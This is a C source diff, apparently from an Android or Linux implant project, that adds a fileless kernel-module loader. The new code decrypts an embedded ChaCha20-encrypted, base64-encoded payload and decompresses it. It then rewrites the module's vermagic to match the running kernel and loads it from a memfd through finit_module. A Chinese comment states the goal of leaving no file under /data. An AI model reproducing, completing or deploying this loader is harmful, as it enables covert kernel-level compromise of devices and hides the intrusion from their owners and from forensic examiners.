@@ -11,6 +11,11 @@
 #include "loader.h"
 #include "payload.h"
 #include "inflate.h"
+#include <unistd.h>
+#include <sys/syscall.h>
+#ifndef __NR_finit_module
+#define __NR_finit_module 313
+#endif
 #include "chacha20.h"
 
 #define KEY_MASK 0xA5C3E10Fu
@@ -436,6 +441,107 @@ const char *wind_payload_family = "";
 void wind_payload_set_family(const char *fam)
 {
 	wind_payload_family = fam ? fam : "";
+}
+
+/*
+ * 不落盘加载：解压 + 改 vermagic 都在内存里完成，然后
+ *   memfd_create -> write -> finit_module
+ * memfd 是内存文件，不会在 /data 下留任何文件。
+ * 老内核没有 finit_module 时返回 WPE_NO_SUPPORT，由调用方回退落盘。
+ */
+int wind_payload_load_mem(const char *params)
+{
+	unsigned char *plain = NULL, *raw = NULL;
+	struct wind_payload *hit = NULL;
+	size_t plainlen = 0, i;
+	char release[64];
+	char key[32];
+	long got;
+	int fd, r;
+
+	if (wind_payload_cnt <= 0)
+		return WPE_NO_PAYLOAD;
+	if (current_release(release, sizeof(release)) != 0)
+		return WPE_NO_MATCH;
+
+	hit = (struct wind_payload *)pick_payload(release, wind_payload_family);
+	if (!hit)
+		return WPE_NO_MATCH;
+
+	plain = b64_decode(hit->b64, strlen(hit->b64), &plainlen);
+	if (!plain)
+		return WPE_BAD_B64;
+	if (plainlen != hit->size) {
+		free(plain);
+		return WPE_BAD_SIZE;
+	}
+	key_build(key);
+	chacha20_xor(plain, plainlen, key, hit->nonce);
+	memset(key, 0, sizeof(key));
+
+	if (hit->osize && hit->size != hit->osize) {
+		if (plainlen < 18 || plain[0] != 0x1f || plain[1] != 0x8b) {
+			memset(plain, 0, plainlen);
+			free(plain);
+			return WPE_BAD_SIZE;
+		}
+		raw = malloc(hit->osize);
+		if (!raw) {
+			memset(plain, 0, plainlen);
+			free(plain);
+			return WPE_IO;
+		}
+		got = wind_gunzip(plain, plainlen, raw, hit->osize);
+		memset(plain, 0, plainlen);
+		free(plain);
+		if (got <= 0 || (unsigned int)got != hit->osize) {
+			free(raw);
+			return WPE_IO;
+		}
+		plain = raw;
+		plainlen = (size_t)got;
+	}
+
+	plain = fix_vermagic(plain, &plainlen, release);
+	if (!plain)
+		return WPE_BAD_SIZE;
+	if (plainlen < 4 || plain[0] != 0x7f || plain[1] != 'E') {
+		free(plain);
+		return WPE_BAD_SIZE;
+	}
+
+#ifndef __NR_memfd_create
+#define __NR_memfd_create 319
+#endif
+	fd = (int)syscall(__NR_memfd_create, "wind", 1 /* MFD_CLOEXEC */);
+	if (fd < 0) {
+		free(plain);
+		return WPE_NO_SUPPORT;
+	}
+	for (i = 0; i < plainlen; ) {
+		ssize_t w = write(fd, plain + i, plainlen - i);
+
+		if (w <= 0) {
+			close(fd);
+			free(plain);
+			return WPE_IO;
+		}
+		i += (size_t)w;
+	}
+	memset(plain, 0, plainlen);
+	free(plain);
+
+	r = (int)syscall(__NR_finit_module, fd, params ? params : "", 0);
+	{
+		int saved = errno;
+
+		close(fd);
+		if (r != 0) {
+			errno = saved;
+			return WPE_LOAD_FAIL;
+		}
+	}
+	return WPE_OK;
 }
 
 int wind_payload_extract(const char *dest)
